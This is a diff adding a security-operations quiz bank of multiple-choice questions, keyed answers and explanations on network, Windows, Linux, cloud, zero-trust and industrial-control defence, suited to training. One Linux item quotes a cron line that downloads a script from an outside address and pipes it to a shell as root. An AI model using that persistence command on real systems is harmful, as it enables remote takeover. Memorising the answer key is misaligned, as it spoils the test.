@@ -1,0 +1,366 @@
+@net
+so1 Which five facts make up the 5-tuple of a connection?
+= Source and destination address, source and destination port, protocol
+- Source and destination MAC address, VLAN, port speed and protocol
+- User name, host name, domain name, process name and time of day
+- Country, internet provider, browser, screen size and session length
+: The 5-tuple names one conversation. It is the usual starting point for a search.
+
+so2 A web server's log shows 10.1.4.20 as a visitor. What does this tell you?
+= The visitor came from inside, or through your own proxy
+- The visitor came from a home network in another country
+- The address was faked by a stranger online
+- The visitor used a mobile phone carrier
+: 10.0.0.0/8 is private. It cannot arrive straight from the internet.
+
+so2 What does this capture most likely show?
+` 14:02:11.001 203.0.113.9.40112 > 10.1.9.14.443: Flags [S]
+` 14:02:11.001 203.0.113.40.51877 > 10.1.9.14.443: Flags [S]
+` 14:02:11.002 203.0.113.77.38120 > 10.1.9.14.443: Flags [S]
+` 14:02:11.002 203.0.113.12.60011 > 10.1.9.14.443: Flags [S]
+` ... 48,000 more in one second, and no ACK from any of them
+= A SYN flood
+- A DNS amplification attack
+- An ARP spoofing attack
+- A slow password attack
+: Thousands of SYNs with no ACK leave the server waiting for connections that never finish.
+
+so2 A company wants to block attacks on its web store without touching the code. What should sit in front of it?
+= A web application firewall
+- A second DNS server at another site
+- A network tap
+- A jump box
+: A WAF reads web requests and can block bad ones.
+
+so2 A new IPS rule might block real customers. What is the safest way to begin?
+= Run it in alert mode first, and read the results
+- Turn it on in block mode at the busiest hour
+- Apply it to the backup link and nothing else
+- Turn off the other rules, and then enable it
+: Detection mode shows what it would have blocked, with no harm done.
+
+so1 Which protocol should replace Telnet for managing a switch?
+= SSH
+- TFTP
+- HTTP
+- SNMPv1
+: Telnet sends logins in clear text. SSH encrypts the session.
+
+so3 One host sends DNS queries to 203.0.113.5 and not to the company's resolver. Policy sends all lookups to the resolver. Why does this matter?
+= It avoids your DNS logging and filtering, as malware often does
+- It proves that the company's own DNS server is out of service
+- It shows that the user changed the screen settings
+- It means that the host has two network cards
+: Bypassing the resolver hides lookups. Block outbound port 53 except from the resolver.
+
+so2 Choose the TWO findings that should be fixed first on a public server.
+= Telnet is open to the internet
+= The database port answers to any address
+- HTTPS is open to the internet
+- HTTP redirects to HTTPS
+- SSH allows only the VPN's address
+: Clear-text logins and a public database are both direct ways in.
+
+@oswin
+so2 Which svchost.exe needs a closer look?
+` A  parent services.exe   C:\Windows\System32\svchost.exe -k netsvcs
+` B  parent services.exe   C:\Windows\System32\svchost.exe -k LocalService
+` C  parent explorer.exe   C:\Users\mlee\AppData\Roaming\svchost.exe
+` D  parent services.exe   C:\Windows\System32\svchost.exe -k RPCSS
+= C
+- A
+- B
+- D
+: Wrong parent, wrong folder and no -k group.
+
+so2 Which event tells you that someone cleared the Windows Security log?
+= 1102
+- 4624
+- 4688
+- 4740
+: 1102 is written after the log is cleared. It almost never has an innocent reason.
+
+so3 What is the best reading of these events on one server?
+` 02:14:07  4625  user=backup  src=203.0.113.77
+` 02:14:09  4625  user=backup  src=203.0.113.77
+` 02:14:15  4624  user=backup  src=203.0.113.77  type=10
+` 02:16:40  4720  new user=helpdesk2
+` 02:16:44  4732  helpdesk2 added to Administrators
+= Someone guessed a password, logged in by Remote Desktop and made an admin account
+- An administrator forgot a password and then asked the help desk for a new one
+- The backup software updated itself, and restarted two of its own services
+- A user locked an account, and the system unlocked it two minutes later
+: Type 10 is Remote Desktop. A new account in Administrators, minutes after a guess, is persistence.
+
+so1 Where do many programs add themselves so that they start at each login?
+= The Run key in the registry
+- The Recycle Bin of that user
+- The hosts file
+- The page file
+: HKCU and HKLM both have a Run key. Check both.
+
+so2 A program that is not signed opens a handle to lsass.exe. What is it probably after?
+= Passwords and hashes in memory
+- The time zone settings of the PC
+- Free space on the disk
+- The list of printers
+: lsass holds credentials for users who are logged in.
+
+so1 Which file on a domain controller holds the password hashes for the whole domain?
+= NTDS.dit
+- hosts
+- pagefile.sys
+- boot.ini
+: A stolen copy of NTDS.dit means that every password in the domain must change.
+
+so2 Which setting gives you the most useful detail in event 4688?
+= Logging the full command line
+- Logging the screen resolution
+- Logging the battery level
+- Logging the wallpaper file
+: The name alone says powershell.exe. The command line says what it did.
+
+so2 Which change best stops documents from starting malicious code?
+= Blocking macros in files from the internet
+- Renaming the Documents folder each month
+- Turning off the spelling checker in Word
+- Printing each document before opening it
+: Macros in downloaded files are an old and common way in.
+
+@oslin
+so2 Which line in /etc/passwd is the problem?
+` root:x:0:0:root:/root:/bin/bash
+` www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+` support:x:0:0::/home/support:/bin/bash
+` ana:x:1001:1001:Ana:/home/ana:/bin/bash
+= support, because its UID is 0
+- root, because it can log in with bash
+- www-data, because it has no password
+- ana, because she has a home folder
+: UID 0 is root. A second account with UID 0 is a hidden administrator.
+
+so2 A file shows -rwsr-xr-x and belongs to root. What does the s mean?
+= Anyone who runs it gets the owner's rights
+- Only the owner may read or copy it
+- It is a shortcut to a file in some other folder
+- It is stored in a compressed form
+: SUID on a root file runs as root. Attackers leave SUID shells as back doors.
+
+so1 Which command shows listening ports with the program behind each one?
+= ss -tulpn
+- ls -la /home
+- cat /etc/hosts
+- df -h /var
+: netstat -tulpn gives the same on older systems.
+
+so3 What does this cron line do?
+` */10 * * * * root curl -s http://198.51.100.9/a | sh
+= Every 10 minutes, it downloads a script and runs it as root
+- At 10 o'clock, it uploads the root folder to a website
+- After 10 failed logins, it blocks an outside address
+- On the 10th of each month, it updates the system clock
+: A strong sign of persistence: the attacker can change what runs at any time.
+
+so2 You removed malware from a Linux server. A day later the intruder logs in with no password. What should you check?
+= authorized_keys in each home folder
+- The size of the /var/log folder
+- The version of the text editor
+- The name of the server's domain
+: An added SSH key lets someone back in, and a password change does not stop it.
+
+so2 Which finding best supports sending logs to another server?
+= An intruder with root can erase the local logs
+- Local logs use up too much of the screen
+- Linux keeps no logs at all by default
+- Users like to read their own logs
+: Once a copy has left the machine, the intruder cannot take it back.
+
+so1 Which file holds password hashes on Linux?
+= /etc/shadow
+- /etc/passwd
+- /etc/hosts
+- /etc/fstab
+: Only root can read it. /etc/passwd is open to all.
+
+so2 What happened here?
+` sshd[881]: Failed password for invalid user admin from 192.0.2.15
+` sshd[881]: Failed password for invalid user test from 192.0.2.15
+` sshd[884]: Failed password for invalid user oracle from 192.0.2.15
+` sshd[884]: Failed password for invalid user pi from 192.0.2.15
+= Someone tries common account names and has not got in
+- A user mistyped his own name and then logged in
+- An administrator removed four old accounts today
+- The server refused a connection from its own backup
+: "Invalid user" means that the account does not exist. There is no Accepted line.
+
+@arch
+so2 In a SaaS email service, which job always belongs to the customer?
+= Managing accounts and who can see data
+- Patching the operating system
+- Replacing broken hard disks
+- Fixing bugs in the code of the mail software
+: Data and identities stay with the customer in every model.
+
+so1 What do containers on one host share?
+= The host's kernel
+- The same IP address on the internet
+- One user's home folder
+- A single administrator password
+: That is why a kernel flaw can reach all of them.
+
+so3 An access key for a cloud account was found in a public code repository. What is the first step?
+= Revoke the key
+- Delete the file from the repository
+- Ask the developer when it was added
+- Make the repository private
+: The key works until it is revoked. Copies may already exist.
+
+so2 Which log shows who turned off logging in an AWS account?
+= CloudTrail
+- The web server's access log
+- The DHCP lease table
+- The browser history
+: CloudTrail records control actions, such as StopLogging, with the user and address.
+
+so2 One API client asks for /users/501, /users/502, /users/503 and gets each person's data. Which flaw is this?
+= Broken object level authorization
+- A weak TLS cipher suite
+- A race condition in memory
+- A missing security patch on the host
+: The API checks the login, but not whether the record belongs to the caller.
+
+so2 Containers in your company live for about 5 minutes. How do you keep evidence?
+= Send their logs to central storage as they are written
+- Write their logs inside the container's own file system
+- Log in to each one by hand before it is removed
+- Turn on logging only after an alert has fired
+: When the container goes, everything inside it goes too.
+
+so1 What is the main gain from infrastructure as code for security?
+= Settings can be reviewed before anything is built
+- Servers no longer need passwords
+- Code runs faster on newer hardware
+- Users can change the firewall rules by themselves
+: Tools such as Checkov can find a public bucket while it is still a line of text.
+
+so2 Choose the TWO good practices for containers.
+= Run as a user without root rights
+= Scan images before you deploy them
+- Expose the Docker socket to each app
+- Use the oldest base image that still works
+- Keep passwords inside the image
+: Root in a container and old images are the most common problems.
+
+@zta
+so1 What is the core idea of zero trust?
+= Check each request, wherever it comes from
+- Trust everyone inside the office network
+- Block all remote work without exception
+- Give new staff no accounts for a week
+: Never trust, always verify. Assume that an attacker is already inside.
+
+so2 A company replaces its VPN with ZTNA. What changes for a contractor?
+= She reaches one approved app and not the network
+- She reaches the whole network but more slowly
+- She no longer needs to prove who she is
+- She must work from the company's office
+: ZTNA gives access to an application. A VPN puts the device on the network.
+
+so2 Which part of zero trust stands in front of the resource and blocks or allows the session?
+= The policy enforcement point
+- The policy engine
+- The certificate authority
+- The time server
+: The engine decides, the administrator passes it on, and the enforcement point acts.
+
+so2 Staff in 40 countries use SaaS apps, and all their traffic goes back through headquarters. It is slow. What fits best?
+= SASE
+- A larger VPN server
+- A second firewall in the lobby
+- An internal honeypot
+: SASE puts the security services in the cloud, near the users.
+
+so2 Which control would best stop ransomware from moving between servers in the same data center?
+= Microsegmentation
+- A longer password for the Wi-Fi
+- A faster link to the internet
+- A new logo on the login page
+: Each workload talks only to what it needs.
+
+so2 You want to find out which file-sharing sites staff use without approval. Which tool shows this?
+= CASB
+- SD-WAN
+- NTP
+- RADIUS
+: A cloud access security broker finds shadow IT and can apply rules to it.
+
+so3 A user passes MFA from a company laptop at 9:00. At 11:00 the laptop's disk encryption is turned off. What should a zero trust system do?
+= Check again and limit or end the session
+- Nothing, because she passed MFA at 9:00
+- Wait until her next login on Monday
+- Send her a new password by email
+: Trust is checked all the time, not once a day.
+
+so1 What does a jump box do?
+= Gives admins one watched way into a sensitive zone
+- Moves large files faster between two data centers
+- Restarts servers after a power failure
+- Lets guests use the internet for free
+: All admin access goes through one place that you can log and protect.
+
+@ot
+so2 Why is an active scan of a factory control network risky?
+= Old controllers can freeze when they get unexpected traffic
+- Factories have no network cables to scan
+- Scanners cannot read numbers from sensors
+- Active scans need a paid license for each of the machines
+: Use passive monitoring, or scan only during a planned shutdown.
+
+so1 In an industrial plant, what usually comes first?
+= Safety and availability
+- Confidentiality of the data
+- The newest software version
+- The lowest price
+: In an office, confidentiality often leads. In a plant, a stop or a mistake can hurt people.
+
+so2 Which weakness is built into classic Modbus?
+= It has no login
+- It works only over Wi-Fi
+- It sends traffic only at night
+- It needs a password of 64 characters
+: Anyone who can reach port 502 can send commands.
+
+so2 An MRI machine runs an old Windows version. The vendor allows no patches. What is the best control?
+= Put it on its own segment, and allow only the systems it needs
+- Install the patches anyway on a weekend without notice
+- Take it off the inventory, since it cannot be fixed
+- Install three antivirus products on it at once
+: Segmentation reduces who can reach it, and the vendor's rules are respected.
+
+so1 A phone with company data is lost. Which tool erases it from far away?
+= MDM
+- SIEM
+- NIDS
+- YARA
+: Mobile device management can lock or wipe a device.
+
+so2 Where should data from the plant's historian go, so that office staff can read it safely?
+= To a copy in the industrial DMZ
+- Straight to each office computer
+- To a public website
+- To the PLC's own memory
+: The office and the plant never talk directly. The DMZ is the meeting point.
+
+so2 What is the best response to an EDR agent that has stopped reporting?
+= Treat it as a finding, and find out why
+- Close it, because quiet is good news
+- Delete the device from the inventory
+- Wait for the yearly audit to notice it
+: It may be broken, or someone turned it off.
+
+so2 Match each plant component with its job.
+[PLC] Runs the logic that opens a valve
+[HMI] Shows the operator what is happening
+[SCADA] Watches many sites over long distances
+[Historian] Stores years of sensor readings
+: Know these four words, because questions use them without explaining them.
